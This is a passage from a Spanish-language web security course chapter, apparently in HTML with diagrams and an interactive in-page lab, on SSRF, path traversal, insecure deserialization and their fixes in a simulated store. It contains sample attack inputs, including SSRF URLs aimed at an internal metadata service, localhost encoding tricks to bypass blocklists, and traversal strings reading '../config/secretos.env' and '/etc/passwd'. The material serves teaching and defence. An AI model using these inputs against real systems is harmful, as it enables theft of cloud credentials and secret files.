+</svg></div><figcaption><b>F4 de punta a punta, paso a paso.</b> Participantes: el atacante (con una cuenta de la tienda), la tienda y el servicio interno de metadatos. (1) El atacante envía una URL interna a <code>/importar-imagen</code>. (2) La tienda, que está dentro de la red, la pide con su propio cliente HTTP. (3) El servicio interno responde: confía en la tienda y no sabe quién la mandó. (4) La tienda devuelve esa respuesta al atacante, y las credenciales cruzan la frontera de confianza hacia afuera. La lista de lo permitido del modo seguro corta el paso 2.</figcaption></figure><div class="caso"><b>Un caso real</b><p>En julio de 2019 Capital One reveló que alguien había accedido a datos de unos 100 millones de personas en EE. UU. y 6 millones en Canadá. Según la acusación federal, la intrusa aprovechó un cortafuegos de aplicación web mal configurado en un servidor de una nube y obtuvo las credenciales de su rol; y según análisis públicos posteriores, el vector fue un SSRF. En noviembre de 2019, AWS (<i>Amazon Web Services</i>) lanzó la versión 2 de su servicio de metadatos (IMDSv2, <i>Instance Metadata Service</i>), que exige una sesión iniciada con un <code>PUT</code> y un token, precisamente para frenar la SSRF, los proxies abiertos y los cortafuegos de aplicación mal configurados. <a href="https://aws.amazon.com/blogs/security/defense-in-depth-open-firewalls-reverse-proxies-ssrf-vulnerabilities-ec2-instance-metadata-service/" target="_blank" rel="noopener">Anuncio de AWS</a> · <a href="https://www.justice.gov/usao-wdwa/pr/former-seattle-tech-worker-indicted-federal-charges-wire-fraud-and-computer-data-theft" target="_blank" rel="noopener">Comunicado del Departamento de Justicia</a></p></div><figure class="fig fig-arquitectura" id="07-diagrama-5"><div class="lienzo"><svg viewBox="0 0 900 500" style="min-width:760px" role="img" aria-label="SSRF en la función importar imagen de la tienda del curso. El navegador del atacante, con sesión, envía POST /importar-imagen con una URL. La tienda, dentro de su red, pide esa URL con su cliente HTTP. Si la URL apunta al servicio interno de metadatos en 127.0.0.1:8081, ese servicio responde con las credenciales falsas del rol tienda-rol, que la tienda muestra al atacante. La frontera de confianza separa a Internet de la red interna. En el modo seguro solo se acepta https://imagenes.tienda.ejemplo.com. Abajo, el recorrido de rutas en /descargas?archivo=: los puntos punto barra suben fuera de la carpeta de descargas hasta el archivo de secretos; en el modo seguro solo se aceptan nombres factura guion cinco dígitos punto txt, con sesión y de un pedido propio." xmlns="http://www.w3.org/2000/svg"><defs><marker id="f75-m" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--muted)"/></marker><marker id="f75-w" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--warm)"/></marker><marker id="f75-g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--good)"/></marker><marker id="f75-a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--accent)"/></marker></defs>
+<text x="20" y="22" class="t t-xs t-b t-m" text-anchor="start">F4 · SSRF EN /importar-imagen  ·  F5 · RECORRIDO DE RUTAS EN /descargas</text>
+<rect x="20" y="50" width="170" height="110" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="105" y="76" class="t t-s t-b" text-anchor="middle">Atacante</text>
+<text x="105" y="96" class="t t-xs t-m" text-anchor="middle">(con una cuenta de la tienda)</text>
+<rect x="300" y="50" width="200" height="110" rx="6" class="caja"/>
+<text x="400.0" y="70" class="t t-s t-b" text-anchor="middle">Tienda (servidor)</text>
+<text x="400" y="96" class="t t-xs t-m" text-anchor="middle">pide la URL con su</text>
+<text x="400" y="109" class="t t-xs t-m" text-anchor="middle">propio cliente HTTP</text>
+<rect x="670" y="50" width="210" height="110" rx="6" class="caja"/>
+<text x="775.0" y="70" class="t t-s t-b" text-anchor="middle">Servicio de metadatos</text>
+<text x="775" y="96" class="t t-xs t-mono" text-anchor="middle">127.0.0.1:8081</text>
+<text x="775" y="109" class="t t-xs t-m" text-anchor="middle">(imita 169.254.169.254)</text>
+<line x1="245" y1="40" x2="245" y2="175" style="stroke:var(--warm);stroke-width:1.5" stroke-dasharray="5 4"/>
+<text x="251" y="46" class="t t-xs" text-anchor="start" style="fill:var(--warm)">frontera: Internet | red interna</text>
+<line x1="190" y1="90" x2="298" y2="90" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f75-w)"/>
+<text x="245" y="82" class="t t-s" text-anchor="middle" style="fill:var(--warm)">url=http://127.0.0.1:8081/…</text>
+<line x1="500" y1="90" x2="668" y2="90" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f75-w)"/>
+<text x="584" y="82" class="t t-s" text-anchor="middle" style="fill:var(--warm)">GET /latest/meta-data/iam/…</text>
+<line x1="668" y1="130" x2="502" y2="130" style="stroke:var(--muted);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f75-m)"/>
+<text x="584" y="122" class="t t-s" text-anchor="middle">AccessKeyId: AKIAEJEMPLO0000FALSO</text>
+<line x1="298" y1="140" x2="192" y2="140" style="stroke:var(--warm);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f75-w)"/>
+<text x="245" y="156" class="t t-s" text-anchor="middle" style="fill:var(--warm)">las credenciales</text>
+<text x="20" y="196" class="t t-xs" text-anchor="start" style="fill:var(--good)">Segura: solo https://imagenes.tienda.ejemplo.com; el resto da 400 y la tienda nunca llega a pedir nada.</text>
+<text x="20" y="232" class="t t-xs t-b t-m" text-anchor="start">F5 · RECORRIDO DE RUTAS (SISTEMA DE ARCHIVOS SIMULADO)</text>
+<text x="20" y="260" class="t t-s t-mono" text-anchor="start">/srv/tienda/descargas/</text>
+<text x="190" y="260" class="t t-s t-b" text-anchor="middle">+</text>
+<text x="210" y="260" class="t t-s t-mono" text-anchor="start" style="fill:var(--warm)">archivo = ../config/secretos.env</text>
+<text x="20" y="284" class="t t-s t-mono" text-anchor="start">normpath → /srv/tienda/config/secretos.env</text>
+<rect x="20" y="300" width="420" height="175" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="34" y="322" class="t t-s t-b" text-anchor="start" style="fill:var(--warm)">Modo vulnerable</text>
+<text x="34" y="344" class="t t-xs t-mono" text-anchor="start">/descargas?archivo=factura-59521.txt → la factura</text>
+<text x="34" y="361" class="t t-xs t-mono" text-anchor="start">…?archivo=../config/secretos.env → PASARELA_CLAVE=…falso…</text>
+<text x="34" y="378" class="t t-xs t-mono" text-anchor="start">…?archivo=../../../etc/passwd → un passwd falso</text>
+<text x="34" y="395" class="t t-xs t-mono" text-anchor="start"></text>
+<text x="34" y="412" class="t t-xs t-mono" text-anchor="start">La ruta se normaliza y se lee sin comprobar</text>
+<text x="34" y="429" class="t t-xs t-mono" text-anchor="start">que siga dentro de /srv/tienda/descargas/.</text>
+<rect x="460" y="300" width="420" height="175" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="474" y="322" class="t t-s t-b" text-anchor="start" style="fill:var(--good)">Modo seguro</text>
+<text x="474" y="344" class="t t-xs" text-anchor="start">Solo se acepta el patrón factura-NNNNN.txt:</text>
+<text x="474" y="361" class="t t-xs" text-anchor="start">una lista de lo permitido, no de lo prohibido.</text>
+<text x="474" y="378" class="t t-xs" text-anchor="start">y solo con sesión y de un pedido tuyo.</text>
+<text x="474" y="395" class="t t-xs" text-anchor="start">…?archivo=../config/secretos.env → 404</text>
+<text x="474" y="412" class="t t-xs" text-anchor="start">…?archivo=factura-59521.txt (con sesión de Renata) → 200</text>
+<text x="474" y="429" class="t t-xs" text-anchor="start">En un sistema real, además: ruta resuelta dentro de la carpeta.</text>
+</svg></div><figcaption><b>F4 y F5 de un vistazo.</b> Arriba, la SSRF: el atacante, con una cuenta, manda una URL a <code>/importar-imagen</code>; la tienda, dentro de su red, la pide al servicio interno de metadatos y devuelve las credenciales falsas. La línea punteada es la frontera de confianza entre Internet y la red interna. Abajo, el recorrido de rutas de la siguiente sección, en el modo vulnerable (izquierda) y en el seguro (derecha), que además pide sesión y que la factura sea de tu pedido.</figcaption></figure><div class="prose"><p>La defensa debe estar en el <b>servidor</b>, no en el aspecto de la URL. Las que fallan: la <b>lista negra por texto</b> («no se aceptan URL con <code>127.0.0.1</code> o <code>localhost</code>»), porque la misma máquina se escribe de muchas formas (<code>127.1</code>, <code>2130706433</code>, un dominio que resuelve a <code>127.0.0.1</code>, <code>[::1]</code>, un <code>@</code> que cambia qué parte es el dominio) y porque muchos clientes las normalizan (cuáles funcionan depende del sistema: <code>curl</code> y los navegadores aceptan casi todas; la biblioteca <code>urllib</code> de Python que usa la tienda las rechazó en Windows, donde falla la resolución del nombre, pero en Linux y macOS la función <code>inet_aton</code> acepta varias), y porque una redirección posterior puede apuntar adentro. La defensa que funciona es la <b>lista de lo permitido</b> (<i>allowlist</i>): el modo seguro solo acepta <code>https://imagenes.tienda.ejemplo.com</code>, comparando el esquema y el nombre ya interpretado, y responde 400 a todo lo demás. Si la función debe permitir destinos variables, se resuelve el nombre, se comprueba que la IP no sea privada ni de enlace local, se conecta a <b>esa</b> IP y se desactivan las redirecciones; y en la nube, se activa IMDSv2. La <a href="https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html" target="_blank" rel="noopener">hoja de la OWASP sobre SSRF</a> detalla cada capa.</p></div><div class="lab" id="07-lab-2"><div class="lab-title"><span class="tag">Laboratorio</span><h3>SSRF: la función «importar imagen desde una URL» de la tienda, y las direcciones internas que alcanza</h3></div><p class="hint">Elige una URL del menú y una defensa. Sin defensa, la de las credenciales llega al servicio de metadatos y la tienda devuelve la respuesta falsa. Con la «lista negra por texto» se bloquea <code>127.0.0.1</code> y <code>localhost</code>, pero las demás formas de escribir la misma dirección siguen pasando en un cliente que las normaliza. Con la «lista de lo permitido» solo pasa <code>https://imagenes.tienda.ejemplo.com</code>; prueba el dominio que empieza igual y el truco de la arroba.</p><style>
+[id="07-lab-2"] .c7l2-caja{border:1px solid var(--line);border-radius:10px;background:var(--card);padding:10px 12px;min-width:0}
+[id="07-lab-2"] .c7l2-rot{font:700 .7rem var(--f-display);letter-spacing:.1em;text-transform:uppercase;color:var(--muted);display:block;margin:0 0 6px}
+[id="07-lab-2"] .c7l2-sv{overflow-x:auto;max-width:100%}
+[id="07-lab-2"] svg.c7l2-svg{display:block;width:100%;min-width:620px;height:auto;font-family:var(--f-display)}
+[id="07-lab-2"] .c7l2-nodo{fill:var(--card);stroke:var(--line);stroke-width:1.3}
+[id="07-lab-2"] .c7l2-nodo.int{fill:var(--warm-soft);stroke:var(--warm)}
+[id="07-lab-2"] .c7l2-nodo.hit{stroke:var(--warm);stroke-width:3}
+[id="07-lab-2"] .c7l2-nodo.ok{fill:var(--good-soft);stroke:var(--good)}
+[id="07-lab-2"] .c7l2-tx{fill:var(--ink);font:600 12px var(--f-display)}
+[id="07-lab-2"] .c7l2-tm{fill:var(--muted);font:500 10.5px var(--f-mono)}
+[id="07-lab-2"] .c7l2-fl{stroke:var(--muted);stroke-width:1.6;fill:none}
+[id="07-lab-2"] .c7l2-fl.w{stroke:var(--warm);stroke-width:2.4}
+[id="07-lab-2"] .c7l2-fl.g{stroke:var(--good);stroke-width:2.4}
+[id="07-lab-2"] .c7l2-fr{stroke:var(--warm);stroke-width:1.5;stroke-dasharray:5 4;fill:none}
+[id="07-lab-2"] .c7l2-in{width:100%;font:500 .86rem var(--f-mono);padding:6px 8px;border:1px solid var(--line);border-radius:6px;background:var(--card);color:var(--ink);box-sizing:border-box}
+[id="07-lab-2"] .c7l2-pre{font:500 .8rem var(--f-mono);margin:0;white-space:pre-wrap;overflow-wrap:anywhere}
+[id="07-lab-2"] .c7l2-pan{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,300px),1fr));gap:12px;align-items:start;margin-top:12px}
+</style>
+<div class="btns" role="group" aria-label="Defensa de la tienda">
+  <button type="button" class="primary" id="c7l2-m0" aria-pressed="true">Sin defensa (vulnerable)</button>
+  <button type="button" id="c7l2-m1" aria-pressed="false">Lista negra por texto</button>
+  <button type="button" id="c7l2-m2" aria-pressed="false">Lista de lo permitido (segura)</button>
+</div>
+<div class="opciones">
+  <label>URL de ejemplo
+    <select id="c7l2-pre"></select>
+  </label>
+  <label>URL que pide «importar imagen» (<code>url</code>)
+    <input type="text" id="c7l2-url" class="c7l2-in" spellcheck="false" autocomplete="off">
+  </label>
+</div>
+<div class="c7l2-caja" style="margin-top:12px"><span class="c7l2-rot">Adónde llega la petición del servidor</span><div class="c7l2-sv"><svg id="c7l2-svg" class="c7l2-svg" viewBox="0 0 760 280" role="img" aria-label="La tienda recibe una URL del atacante y la pide desde dentro de su red: puede llegar a una imagen pública, al servicio interno de metadatos o a otro destino de Internet, o quedar bloqueada por la defensa"></svg></div></div>
+<div class="c7l2-pan">
+  <div class="c7l2-caja"><span class="c7l2-rot">Cómo la lee el servidor</span><p class="c7l2-pre" id="c7l2-parse"></p></div>
+  <div class="c7l2-caja"><span class="c7l2-rot">Lo que la tienda muestra al atacante</span><p class="c7l2-pre" id="c7l2-resp"></p></div>
+</div>
+<div class="readout texto" id="c7l2-out" aria-live="polite"><span>Cargando…</span></div>
+<p class="hint">Simulación en la página: no se hace ninguna petición de red. El lab supone un cliente HTTP que normaliza el nombre como un navegador. Las respuestas del servicio interno son las de <code>tienda_lab.py</code> (credenciales falsas). La «lista negra por texto» busca <code>127.0.0.1</code> y <code>localhost</code> en el texto de la URL; la segura acepta solo <code>https://imagenes.tienda.ejemplo.com</code>.</p></div></section>
+<section><h2>Deserialización insegura y recorrido de rutas</h2><div class="prose"><p><b>Deserializar</b> (<i>deserialize</i>) es reconstruir un objeto a partir de bytes. Si el formato permite que esos bytes indiquen <b>qué clases instanciar y con qué valores</b>, quien controla los bytes controla qué código corre. La documentación de Python advierte que <code>pickle</code> no es seguro para datos que no vengan de una fuente de confianza: un archivo <code>pickle</code> puede ejecutar código arbitrario al cargarse. El patrón es CWE-502 y se conoce en Java, PHP y .NET; su explotación suele usar «cadenas de <i>gadgets</i>» (clases ya presentes en la aplicación que, encadenadas, hacen algo peligroso: la misma idea del ROP del capítulo 4, a nivel de objetos). La defensa de fondo: <b>no deserializar datos no confiables con formatos que instancian objetos</b>; para datos que cruzan una frontera, un formato solo de datos (JSON, <i>JavaScript Object Notation</i>) con un esquema validado, o firmar lo que deserializas. La <a href="https://cheatsheetseries.owasp.org/cheatsheets/Deserialization_Cheat_Sheet.html" target="_blank" rel="noopener">hoja de la OWASP</a> lo desarrolla; la tienda no tiene esta falla.</p><p>El <b>recorrido de rutas</b> (<i>path traversal</i>, CWE-22) es la inyección en un intérprete más pequeño: el sistema de archivos, que lee <code>..</code> como «sube un directorio». En la F5, <code>/descargas?archivo=</code> une la carpeta de facturas con lo que escribe el usuario y normaliza el resultado: <code>archivo=../config/secretos.env</code> resuelve a <code>/srv/tienda/config/secretos.env</code> y entrega <code>PASARELA_CLAVE=pe_test_0000ejemplo0000falso0000</code>; con <code>../../../etc/passwd</code> sale un <code>passwd</code> falso, el que dice que el usuario <code>tienda</code> tiene el uid 1001 y le da al atacante el nombre de la cuenta que usará en el capítulo 10. El sistema de archivos de la tienda es <b>simulado</b>: ninguna de estas consultas toca el disco de tu computador.</p><p>La defensa del modo seguro es una <b>lista de lo permitido</b>: el nombre debe cumplir <code>factura-\d{5}\.txt</code>, y además hace falta una sesión y que la factura sea de un pedido tuyo; cualquier otra cosa da 404. Es más fuerte que intentar bloquear <code>..</code>, porque hay formas de escribirlo (codificación de URL, doble codificación, separadores de Windows) que una lista de lo prohibido siempre olvida. En un sistema real, además: resolver la ruta final y comprobar que sigue <b>dentro</b> de la carpeta permitida, y que el proceso corra con una cuenta que no pueda leer lo que no debe.</p></div><figure class="fig fig-flujo" id="07-diagrama-8"><div class="lienzo"><svg viewBox="0 0 900 495" style="min-width:760px" role="img" aria-label="F5, el recorrido de rutas, paso a paso. Participantes: el atacante, la tienda y el sistema de archivos simulado. Paso 1: el atacante pide /descargas con archivo igual a punto punto barra config barra secretos punto env. Paso 2: la tienda une ese nombre a la carpeta de facturas, normaliza la ruta y la lee sin comprobar adónde llegó. Paso 3: el archivo de secretos responde. Paso 4: la tienda lo entrega como si fuera una factura. En el modo seguro la tienda exige sesión, un nombre factura guion cinco dígitos punto txt y un pedido propio; si no, responde 404 y el paso 2 no ocurre." xmlns="http://www.w3.org/2000/svg"><defs><marker id="f78-m" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--muted)"/></marker><marker id="f78-w" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--warm)"/></marker><marker id="f78-g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--good)"/></marker><marker id="f78-a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--accent)"/></marker></defs>
+<text x="20" y="22" class="t t-xs t-b t-m" text-anchor="start">F5 · RECORRIDO DE RUTAS EN /descargas, PASO A PASO</text>
+<rect x="10" y="40" width="170" height="34" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="95" y="61" class="t t-s t-b" text-anchor="middle">Atacante</text>
+<line x1="95" y1="76" x2="95" y2="396" class="vida"/>
+<rect x="240" y="40" width="170" height="34" rx="6" class="caja"/>
+<text x="325" y="61" class="t t-s t-b" text-anchor="middle">Tienda (servidor)</text>
+<line x1="325" y1="76" x2="325" y2="396" class="vida"/>
+<rect x="470" y="40" width="170" height="34" rx="6" class="caja"/>
+<text x="555" y="61" class="t t-s t-b" text-anchor="middle">Archivos (simulados)</text>
+<line x1="555" y1="76" x2="555" y2="396" class="vida"/>
+<line x1="97" y1="125" x2="323" y2="125" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f78-w)"/>
+<circle cx="113" cy="125" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="113" y="129" class="t t-s t-b" text-anchor="middle">1</text>
+<text x="218.0" y="113" class="t t-s t-mono" text-anchor="middle">GET /descargas</text>
+<text x="218.0" y="144" class="t t-xs" text-anchor="middle">archivo=../config/secretos.env</text>
+<line x1="327" y1="205" x2="553" y2="205" style="stroke:var(--warm);stroke-width:1.8" marker-end="url(#f78-w)"/>
+<circle cx="343" cy="205" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="343" y="209" class="t t-s t-b" text-anchor="middle">2</text>
+<text x="448.0" y="193" class="t t-s t-mono" text-anchor="middle">carpeta + archivo → ruta</text>
+<text x="448.0" y="224" class="t t-xs" text-anchor="middle">/srv/tienda/config/secretos.env</text>
+<line x1="553" y1="285" x2="327" y2="285" style="stroke:var(--muted);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f78-m)"/>
+<circle cx="537" cy="285" r="10" class="caja" style="fill:var(--card);stroke:var(--muted);stroke-width:1.5"/>
+<text x="537" y="289" class="t t-s t-b" text-anchor="middle">3</text>
+<text x="432.0" y="273" class="t t-xs t-mono" text-anchor="middle">PASARELA_CLAVE=pe_test_…falso…</text>
+<text x="432.0" y="304" class="t t-xs" text-anchor="middle">clave falsa de ejemplo</text>
+<line x1="323" y1="355" x2="97" y2="355" style="stroke:var(--warm);stroke-width:1.8" stroke-dasharray="5 4" marker-end="url(#f78-w)"/>
+<circle cx="307" cy="355" r="10" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="307" y="359" class="t t-s t-b" text-anchor="middle">4</text>
+<text x="202.0" y="343" class="t t-s t-mono" text-anchor="middle">200 con el archivo</text>
+<text x="202.0" y="374" class="t t-xs" text-anchor="middle">se entrega como si fuera una factura</text>
+<rect x="690" y="103" width="195" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="700" y="120" class="t t-xs t-b" text-anchor="start">ENTRADA</text>
+<text x="700" y="136" class="t t-xs" text-anchor="start">el nombre lo escribe el atacante</text>
+<rect x="690" y="183" width="195" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="700" y="200" class="t t-xs t-b" text-anchor="start">SUMIDERO</text>
+<text x="700" y="216" class="t t-xs" text-anchor="start">se lee sin ver adónde llegó</text>
+<rect x="690" y="263" width="195" height="44" rx="6" class="caja" style="fill:var(--card);stroke:var(--muted);stroke-width:1.5"/>
+<text x="700" y="280" class="t t-xs t-b" text-anchor="start">FUERA DE LA CARPETA</text>
+<text x="700" y="296" class="t t-xs" text-anchor="start">el secreto no es una factura</text>
+<rect x="690" y="333" width="195" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="700" y="350" class="t t-xs t-b" text-anchor="start">FUGA</text>
+<text x="700" y="366" class="t t-xs" text-anchor="start">el secreto sale por la web</text>
+
+<rect x="20" y="410" width="860" height="62" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="34" y="434" class="t t-s t-b" text-anchor="start" style="fill:var(--good)">Modo seguro: sin sesión, con un nombre que no sea factura-NNNNN.txt o con un pedido ajeno, responde 404.</text>
+<text x="34" y="454" class="t t-s" text-anchor="start">El paso 2 nunca ocurre: la tienda comprueba el nombre y el dueño antes de leer nada.</text>
+</svg></div><figcaption><b>F5 de punta a punta, paso a paso.</b> Participantes: el atacante, la tienda y el sistema de archivos simulado. (1) El atacante pide <code>/descargas</code> con un nombre que sube de carpeta. (2) La tienda lo une a la carpeta de facturas, normaliza la ruta y la lee sin comprobar adónde llegó. (3) El archivo de secretos responde. (4) La tienda lo entrega como si fuera una factura. En el modo seguro la tienda corta antes del paso 2: pide sesión, acepta solo <code>factura-NNNNN.txt</code> y que el pedido sea tuyo.</figcaption></figure></section>
+<section><h2>Las defensas de punta a punta: el OWASP Top 10, CSP, CORS y cookies seguras</h2><div class="prose"><p>Las cinco correcciones son aplicaciones de la misma idea, y se resumen así:</p></div><figure class="fig fig-comparacion" id="07-diagrama-6"><div class="lienzo"><svg viewBox="0 0 900 470" style="min-width:760px" role="img" aria-label="Las defensas de punta a punta de la tienda del curso. Una tabla de cinco filas con la falla, la causa y la corrección que aplica el modo seguro. F1 inyección SQL: consulta parametrizada. F2 XSS: codificar la salida, cookie con HttpOnly y política de seguridad de contenido. F3 CSRF: token y cookie SameSite Strict. F4 SSRF: solo la URL de imágenes permitida. F5 recorrido de rutas: solo nombres factura guion cinco dígitos punto txt, con sesión y de un pedido propio. Abajo, las tres cabeceras que el modo seguro envía en toda respuesta." xmlns="http://www.w3.org/2000/svg"><defs><marker id="f76-m" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--muted)"/></marker><marker id="f76-w" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--warm)"/></marker><marker id="f76-g" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--good)"/></marker><marker id="f76-a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" style="fill:var(--accent)"/></marker></defs>
+<text x="20" y="22" class="t t-xs t-b t-m" text-anchor="start">LAS FALLAS F1 A F5 Y SU CORRECCIÓN EN EL MODO SEGURO</text>
+<text x="26" y="50" class="t t-xs t-b" text-anchor="start">FALLA</text>
+<text x="116" y="50" class="t t-xs t-b" text-anchor="start">CAUSA</text>
+<text x="386" y="50" class="t t-xs t-b" text-anchor="start">CORRECCIÓN (tienda_lab.py --segura)</text>
+<rect x="20" y="60" width="86" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="63" y="87" class="t t-s t-b" text-anchor="middle">F1 · SQL</text>
+<rect x="110" y="60" width="262" height="44" rx="6" class="caja"/>
+<text x="120" y="87" class="t t-s" text-anchor="start">la entrada se pega dentro de la consulta</text>
+<rect x="376" y="60" width="504" height="44" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="386" y="87" class="t t-s" text-anchor="start">consulta parametrizada con ?; error genérico, sin detalle</text>
+<rect x="20" y="114" width="86" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="63" y="141" class="t t-s t-b" text-anchor="middle">F2 · XSS</text>
+<rect x="110" y="114" width="262" height="44" rx="6" class="caja"/>
+<text x="120" y="141" class="t t-s" text-anchor="start">la reseña se imprime sin codificar</text>
+<rect x="376" y="114" width="504" height="44" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="386" y="141" class="t t-s" text-anchor="start">html.escape en la salida, HttpOnly + SameSite, CSP script-src &#x27;none&#x27;</text>
+<rect x="20" y="168" width="86" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="63" y="195" class="t t-s t-b" text-anchor="middle">F3 · CSRF</text>
+<rect x="110" y="168" width="262" height="44" rx="6" class="caja"/>
+<text x="120" y="195" class="t t-s" text-anchor="start">un GET cambia la dirección, sin token</text>
+<rect x="376" y="168" width="504" height="44" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="386" y="195" class="t t-s" text-anchor="start">POST con token csrf ligado a la sesión; GET da 404</text>
+<rect x="20" y="222" width="86" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="63" y="249" class="t t-s t-b" text-anchor="middle">F4 · SSRF</text>
+<rect x="110" y="222" width="262" height="44" rx="6" class="caja"/>
+<text x="120" y="249" class="t t-s" text-anchor="start">el servidor pide cualquier URL</text>
+<rect x="376" y="222" width="504" height="44" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="386" y="249" class="t t-s" text-anchor="start">solo https://imagenes.tienda.ejemplo.com</text>
+<rect x="20" y="276" width="86" height="44" rx="6" class="caja" style="fill:var(--warm-soft);stroke:var(--warm);stroke-width:1.5"/>
+<text x="63" y="303" class="t t-s t-b" text-anchor="middle">F5 · rutas</text>
+<rect x="110" y="276" width="262" height="44" rx="6" class="caja"/>
+<text x="120" y="303" class="t t-s" text-anchor="start">se normaliza la ruta y se lee</text>
+<rect x="376" y="276" width="504" height="44" rx="6" class="caja" style="fill:var(--good-soft);stroke:var(--good);stroke-width:1.5"/>
+<text x="386" y="303" class="t t-s" text-anchor="start">solo factura-NNNNN.txt, con sesión y de tu pedido</text>
+<rect x="20" y="340" width="860" height="115" rx="6" class="caja"/>
+<text x="34" y="362" class="t t-xs t-b" text-anchor="start">CABECERAS EN TODA RESPUESTA DEL MODO SEGURO</text>
+<text x="34" y="384" class="t t-s t-mono" text-anchor="start">Content-Security-Policy: default-src &#x27;self&#x27;; script-src &#x27;none&#x27;</text>
+<text x="34" y="403" class="t t-s t-mono" text-anchor="start">X-Content-Type-Options: nosniff</text>
+<text x="34" y="422" class="t t-s t-mono" text-anchor="start">X-Frame-Options: DENY   (frena el clickjacking; hoy se prefiere frame-ancestors en la CSP)</text>
+</svg></div><figcaption><b>F1 a F5 y su corrección en el modo seguro.</b> Cada falla con su causa y la corrección que aplica <code>tienda_lab.py --segura</code>. Abajo, las tres cabeceras que el modo seguro envía en toda respuesta: la CSP, <code>nosniff</code> y <code>X-Frame-Options</code>.</figcaption></figure><div class="prose"><p>Con el CVSS 3.1 de cada una (calculado en el capítulo 1):</p><div class="tbl"><table><thead><tr><th>Falla</th><th>Qué es</th><th>Vector CVSS 3.1</th><th>Puntaje</th></tr></thead><tbody><tr><td>F1</td><td>inyección SQL en <code>/buscar</code></td><td><code>AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</code></td><td>7,5 (alta)</td></tr><tr><td>F2</td><td>XSS almacenado en las reseñas</td><td><code>AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N</code></td><td>5,4 (media)</td></tr><tr><td>F3</td><td>CSRF al cambiar la dirección</td><td><code>AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:L/A:N</code></td><td>4,3 (media)</td></tr><tr><td>F4</td><td>SSRF en <code>/importar-imagen</code></td><td><code>AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:N/A:N</code></td><td>7,7 (alta)</td></tr><tr><td>F5</td><td>recorrido de rutas en <code>/descargas</code></td><td><code>AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</code></td><td>7,5 (alta)</td></tr></tbody></table></div><p>Más allá de cada una, hay cuatro mecanismos del navegador que conviene dominar:</p><ul><li><b>Cabeceras de seguridad.</b> La CSP (qué puede cargar y ejecutar la página), <code>X-Content-Type-Options: nosniff</code> (el navegador respeta el tipo declarado y no lo adivina), <code>X-Frame-Options</code> o <code>frame-ancestors</code> (quién puede enmarcarte) y, para 